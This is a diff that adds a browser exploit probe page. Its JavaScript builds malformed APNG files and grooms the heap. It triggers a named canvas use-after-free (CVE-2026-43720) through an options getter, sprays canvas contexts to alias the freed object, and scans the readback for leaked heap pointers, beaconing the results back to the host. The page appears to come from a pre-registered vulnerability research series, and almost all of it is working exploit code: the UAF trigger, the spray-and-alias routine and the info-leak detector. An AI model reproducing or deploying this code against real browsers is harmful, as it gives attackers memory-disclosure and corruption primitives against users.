@@ -1,0 +1,346 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>fw1423 f10: APNG two-arm leak probe (crossref pre-registered experiment)</title>
+<style>body{font-family:monospace;font-size:11px;margin:8px;white-space:pre-wrap}</style>
+</head>
+<body>
+<pre id="out">f10: APNG overread — Arm1 standalone truncation + Arm2 APNG×UAF combo + valid control (F10- beacons; CRASH_CLASS MODERATE)</pre>
+<script>
+'use strict';
+/*
+  f10-apng-two-arm.html — fw1423 family
+  Implements the PRE-REGISTERED decisive experiment from
+  findings/PASTAWITHPESTO_CROSSREF_2026-12-05.md (§APNG replication):
+    Arm 1 — standalone decoder overread with NONCONFORMING truncation
+            (prior negatives v674b/p595/p657 all used conforming streams:
+            correct CRCs + IEND present). Arms: (a) IDAT DEFLATE cut
+            mid-row (stream EOF, CRC valid), (b) bad fdAT CRC + missing
+            IEND, (c) fcTL dimension mismatch (claims 64x64, data 4x4).
+            Heap groom with a KNOWN byte pattern (0x11..0x88 qwords) so
+            previous-occupant bytes surface in readback; detector scans
+            for the groom pattern AND heap-band f64 (isPointerLike).
+    Arm 2 — APNG × Canvas-UAF combo: trigger CVE-2026-43720 (alpha-getter
+            form, confirmed 11/11 on 14.23), same-type alias, decode the
+            malformed APNG ONTO the aliased canvas, read back via alias
+            getImageData + stale-wrapper getImageData + wrapper numeric
+            fields. ONE trigger only (external "never twice" rule; f6
+            showed multi-trigger safe on 14.23 but stay conservative).
+    Control — valid APNG (correct CRCs + IEND) through the Arm-1 path;
+            must show groom=0 ptrs=0.
+  Success criterion (pre-registered): >=2 fresh boots with heap-band qwords
+  matching the groom pattern or repeating across boots modulo slide,
+  absent in BOTH controls. Less stays [R]-unreplicated.
+  Follow-up arms not in this probe (per crossref): interlace=1, 16-bit,
+  palette/tRNS mismatch, createImageBitmap decode entry, frame-advance
+  rAF ticks — one crash class per page, separate runs.
+*/
+var O = document.getElementById('out');
+function say(s) {
+  O.textContent += '\n' + s;
+  try { new Image().src = '/beacon/F10-' + encodeURIComponent(s.slice(0, 400)) + '?d=' + Date.now(); } catch (e) {}
+}
+function bk(tag, d) { say('F10-' + tag + (d !== undefined ? '-' + String(d).slice(0, 800) : '')); }
+
+bk('START', navigator.userAgent);
+
+// ---------- PNG/APNG builders ----------
+var CRC_TABLE = (function() {
+  var t = [];
+  for (var n = 0; n < 256; n++) {
+    var c = n;
+    for (var k = 0; k < 8; k++) c = (c & 1) ? (0xEDB88320 ^ (c >>> 1)) : (c >>> 1);
+    t[n] = c >>> 0;
+  }
+  return t;
+})();
+function crc32(bytes) {
+  var c = 0xFFFFFFFF;
+  for (var i = 0; i < bytes.length; i++) c = CRC_TABLE[(c ^ bytes[i]) & 0xFF] ^ (c >>> 8);
+  return (c ^ 0xFFFFFFFF) >>> 0;
+}
+function adler32(bytes) {
+  var a = 1, b = 0;
+  for (var i = 0; i < bytes.length; i++) {
+    a = (a + bytes[i]) % 65521;
+    b = (b + a) % 65521;
+  }
+  return ((b << 16) | a) >>> 0;
+}
+function u32be(v) { return [(v >>> 24) & 0xFF, (v >>> 16) & 0xFF, (v >>> 8) & 0xFF, v & 0xFF]; }
+function u16le(v) { return [v & 0xFF, (v >>> 8) & 0xFF]; }
+function u32le(v) { return [v & 0xFF, (v >>> 8) & 0xFF, (v >>> 16) & 0xFF, (v >>> 24) & 0xFF]; }
+
+function chunk(type, data, crcOverride) {
+  var len = u32be(data.length);
+  var body = [];
+  for (var i = 0; i < type.length; i++) body.push(type.charCodeAt(i));
+  body = body.concat(data);
+  var crc = (crcOverride !== undefined) ? crcOverride : crc32(body);
+  return len.concat(body, u32be(crc));
+}
+
+// zlib stream wrapping raw data in a single DEFLATE stored block
+function zlibStored(raw, truncateBytes) {
+  var out = [0x78, 0x01];           // zlib header (CMF/FLG, stored-block friendly)
+  out.push(0x01);                   // BFINAL=1, BTYPE=00 (stored)
+  var n = (truncateBytes !== undefined) ? truncateBytes : raw.length;
+  out = out.concat(u16le(n), u16le((~n) & 0xFFFF));
+  for (var i = 0; i < n; i++) out.push(raw[i]);
+  if (truncateBytes === undefined) {
+    var ad = adler32(raw);
+    out = out.concat([(ad >>> 24) & 0xFF, (ad >>> 16) & 0xFF, (ad >>> 8) & 0xFF, ad & 0xFF]);
+  }
+  return out;
+}
+
+// raw image rows: filter byte 0 + RGBA per pixel
+function rawFrame(w, h, r, g, b) {
+  var raw = [];
+  for (var y = 0; y < h; y++) {
+    raw.push(0);
+    for (var x = 0; x < w; x++) raw.push(r, g, b, 255);
+  }
+  return raw;
+}
+
+function ihdrData(w, h) {
+  return u32be(w).concat(u32be(h), [8, 6, 0, 0, 0]);  // 8-bit RGBA
+}
+function actlData(frames) { return u32be(frames).concat(u32be(0)); }
+function fctlData(seq, w, h) {
+  return u32be(seq).concat(u32be(w), u32be(h), u32be(0), u32be(0), u32be(1), u32be(0), [0, 0]);
+}
+function fdatData(seq, raw) {
+  var z = zlibStored(raw);
+  return u32be(seq).concat(z);
+}
+
+var PNG_SIG = [137, 80, 78, 71, 13, 10, 26, 10];
+
+// variant: 'valid' | 'trunc-idat' | 'bad-crc-noiend' | 'dim-mismatch'
+function buildAPNG(variant) {
+  var W = 4, H = 4;
+  var out = PNG_SIG.slice();
+  out = out.concat(chunk('IHDR', ihdrData(W, H)));
+  out = out.concat(chunk('acTL', actlData(2)));
+  var frame0 = rawFrame(W, H, 255, 0, 0);     // red
+  var frame1 = rawFrame(W, H, 0, 255, 0);     // green
+  var idat = zlibStored(frame0);
+  var fcTL0 = fctlData(0, W, H);
+  var fcTL1 = fctlData(1, W, H);
+  var fdAT = fdatData(1, frame1);
+
+  if (variant === 'dim-mismatch') {
+    // fcTL claims 64x64 but IDAT carries only 4x4 data (over-read arm)
+    out = out.concat(chunk('fcTL', fctlData(0, 64, 64)));
+    out = out.concat(chunk('IDAT', idat));
+    out = out.concat(chunk('fcTL', fcTL1));
+    out = out.concat(chunk('fdAT', fdAT));
+    out = out.concat(chunk('IEND', []));
+    return out;
+  }
+
+  out = out.concat(chunk('fcTL', fcTL0));
+
+  if (variant === 'trunc-idat') {
+    // IDAT DEFLATE cut mid-row (stream EOF; chunk CRC stays VALID to isolate)
+    var cut = idat.slice(0, Math.max(12, Math.floor(idat.length / 3)));
+    out = out.concat(chunk('IDAT', cut));
+    out = out.concat(chunk('fcTL', fcTL1));
+    out = out.concat(chunk('fdAT', fdAT));
+    out = out.concat(chunk('IEND', []));
+    return out;
+  }
+
+  if (variant === 'bad-crc-noiend') {
+    out = out.concat(chunk('IDAT', idat));
+    out = out.concat(chunk('fcTL', fcTL1));
+    // corrupt fdAT CRC, omit IEND entirely
+    out = out.concat(chunk('fdAT', fdAT, crc32(fdatData(1, frame1)) ^ 0xFFFFFFFF));
+    return out;
+  }
+
+  // valid
+  out = out.concat(chunk('IDAT', idat));
+  out = out.concat(chunk('fcTL', fcTL1));
+  out = out.concat(chunk('fdAT', fdAT));
+  out = out.concat(chunk('IEND', []));
+  return out;
+}
+
+function toBlobURL(bytes) {
+  var u8 = new Uint8Array(bytes);
+  var b = new Blob([u8], {type: 'image/png'});
+  return URL.createObjectURL(b);
+}
+
+// ---------- detectors ----------
+var GROOM = [0x11, 0x22, 0x33, 0x44, 0x55, 0x66, 0x77, 0x88];
+
+function isPointerLike(v) {
+  if (typeof v !== 'number' || v !== v) return false;
+  var buf = new ArrayBuffer(8);
+  new Float64Array(buf)[0] = v;
+  var hi = new Uint32Array(buf)[1];
+  return (hi >= 0xFFFF8000 && hi < 0xFFFFFFFF) || (hi >= 0x7F000000 && hi <= 0x7FFFFFFF)
+      || (hi >= 0x00007F00 && hi <= 0x00007FFF);
+}
+
+function scanPixelData(data, label) {
+  // groom-pattern hits (8-byte sequence across 2 RGBA pixels)
+  var groomHits = 0;
+  for (var i = 0; i + 8 <= data.length; i++) {
+    var m = 0;
+    for (var j = 0; j < 8; j++) if (data[i + j] === GROOM[j]) m++;
+    if (m === 8) { groomHits++; if (groomHits <= 3) bk(label + '-GROOMHIT', 'at byte ' + i); }
+  }
+  // heap-band f64 values
+  var ptrs = [];
+  try {
+    var fv = new Float64Array(data.buffer, data.byteOffset, data.byteLength - (data.byteLength % 8));
+    for (var k = 0; k < fv.length; k++) {
+      if (isPointerLike(fv[k])) {
+        ptrs.push('[' + k + ']=' + fv[k]);
+        if (ptrs.length >= 5) break;
+      }
+    }
+  } catch(e) {}
+  // non-black pixel count (legit draws are red/green; any other color = residue)
+  var odd = 0;
+  for (var p = 0; p + 3 < data.length; p += 4) {
+    var r = data[p], g = data[p+1], b = data[p+2];
+    if (!((r===255&&g===0&&b===0)||(r===0&&g===255&&b===0)||(r===0&&g===0&&b===0))) odd++;
+  }
+  bk(label + '-SCAN', 'groom=' + groomHits + ' ptrs=' + ptrs.length + ' oddPixels=' + odd +
+     (ptrs.length > 0 ? ' ' + ptrs.join(' ') : ''));
+  return {groom: groomHits, ptrs: ptrs.length, odd: odd};
+}
+
+function groomHeap() {
+  var held = [];
+  for (var i = 0; i < 100; i++) {
+    var ab = new ArrayBuffer(4096);
+    var u = new Uint8Array(ab);
+    for (var j = 0; j < u.length; j++) u[j] = GROOM[j % 8];
+    held.push(ab);
+  }
+  held = null;
+  // GC pressure so the groomed chunks hit the free list
+  var junk = [];
+  for (var k = 0; k < 3000; k++) junk.push({x: k, y: [k, k + 1]});
+  junk = null;
+  bk('GROOM', '100x4096 groomed + freed');
+}
+
+// ---------- Arm 1: standalone decoder overread ----------
+function arm1(variant, tag) {
+  bk(tag + '-START', 'standalone ' + variant);
+  groomHeap();
+  var url = toBlobURL(buildAPNG(variant));
+  var img = new Image();
+  img.onload = function() {
+    bk(tag + '-LOADED', img.width + 'x' + img.height);
+    var cv = document.createElement('canvas');
+    cv.width = 256; cv.height = 256;
+    var ctx = cv.getContext('2d');
+    try {
+      ctx.drawImage(img, 0, 0);
+      // tick once (frame-advance path) then read at both frame and canvas dims
+      setTimeout(function() {
+        try {
+          var px = ctx.getImageData(0, 0, 64, 64);
+          scanPixelData(px.data, tag + '-F');
+          var px2 = ctx.getImageData(0, 0, 256, 256);
+          scanPixelData(px2.data, tag + '-C');
+        } catch(e) { bk(tag + '-READ', 'ERR:' + e.message.slice(0,50)); }
+        bk(tag + '-DONE', 'survived');
+      }, 120);
+    } catch(e) { bk(tag + '-DRAW', 'ERR:' + e.message.slice(0,50)); bk(tag + '-DONE', 'survived(drawerr)'); }
+  };
+  img.onerror = function() {
+    bk(tag + '-LOADERR', 'decoder refused malformed stream (arm outcome: no decode)');
+    bk(tag + '-DONE', 'survived');
+  };
+  img.src = url;
+}
+
+// ---------- Arm 2: APNG × Canvas-UAF combo ----------
+function triggerUAF() {
+  var inner = null;
+  var cv = document.createElement('canvas');
+  cv.width = 64; cv.height = 64;
+  var opts = {};
+  Object.defineProperty(opts, 'alpha', {
+    get: function() { inner = cv.getContext('2d'); return true; }
+  });
+  try { cv.getContext('bitmaprenderer', opts); } catch(e) {}
+  return {inner: inner, canvas: cv};
+}
+
+function arm2(variant, tag) {
+  bk(tag + '-START', 'combo ' + variant);
+  var uaf = triggerUAF();
+  if (!uaf.inner) { bk(tag + '-FAIL', 'no inner'); return; }
+  var spray = [];
+  for (var i = 0; i < 80; i++) {
+    var c = document.createElement('canvas');
+    c.width = 1; c.height = 1;
+    var ctx = c.getContext('2d');
+    if (ctx) spray.push(ctx);
+  }
+  var SENT = 9001.5;
+  try { uaf.inner.lineWidth = SENT; } catch(e) {}
+  var alias = -1, aliasCanvas = null;
+  for (var i = 0; i < spray.length; i++) {
+    if (spray[i].lineWidth === SENT) { alias = i; aliasCanvas = spray[i].canvas; break; }
+  }
+  bk(tag + '-ALIAS', alias >= 0 ? 'spray[' + alias + ']' : 'NONE');
+  groomHeap();
+  var url = toBlobURL(buildAPNG(variant));
+  var img = new Image();
+  img.onload = function() {
+    bk(tag + '-LOADED', img.width + 'x' + img.height);
+    setTimeout(function() {
+      try {
+        if (aliasCanvas) {
+          var actx = aliasCanvas.getContext('2d');
+          actx.drawImage(img, 0, 0);
+          var px = actx.getImageData(0, 0, 64, 64);
+          scanPixelData(px.data, tag + '-ALIASPX');
+        }
+        // read through the STALE wrapper (dangling inner)
+        try {
+          var pxI = uaf.inner.getImageData(0, 0, 64, 64);
+          scanPixelData(pxI.data, tag + '-INNERPX');
+        } catch(e) { bk(tag + '-INNERPX', 'ERR:' + e.message.slice(0,50)); }
+        // stale wrapper numeric fields after decode
+        var fields = {lw: uaf.inner.lineWidth, ml: uaf.inner.miterLimit, ga: uaf.inner.globalAlpha};
+        var ptrF = [];
+        var fn = ['lw','ml','ga'];
+        for (var j = 0; j < fn.length; j++) if (isPointerLike(fields[fn[j]])) ptrF.push(fn[j]);
+        bk(tag + '-FIELDS', JSON.stringify(fields) + (ptrF.length ? ' PTR:' + ptrF.join(',') : ''));
+      } catch(e) { bk(tag + '-READ', 'ERR:' + e.message.slice(0,50)); }
+      bk(tag + '-DONE', 'survived');
+    }, 120);
+  };
+  img.onerror = function() {
+    bk(tag + '-LOADERR', 'decoder refused malformed stream');
+    bk(tag + '-DONE', 'survived');
+  };
+  img.src = url;
+}
+
+// ---------- run: control first, then arms ----------
+bk('PLAN', 'control=valid, arm1=trunc-idat/bad-crc-noiend/dim-mismatch, arm2=trunc-idat combo');
+arm1('valid', 'CTL');
+setTimeout(function() { arm1('trunc-idat', 'A1a'); }, 600);
+setTimeout(function() { arm1('bad-crc-noiend', 'A1b'); }, 1800);
+setTimeout(function() { arm1('dim-mismatch', 'A1c'); }, 3000);
+setTimeout(function() { arm2('trunc-idat', 'A2'); }, 4200);
+setTimeout(function() { bk('DONE', 'all arms dispatched'); }, 6000);
+</script>
+</body>
+</html>
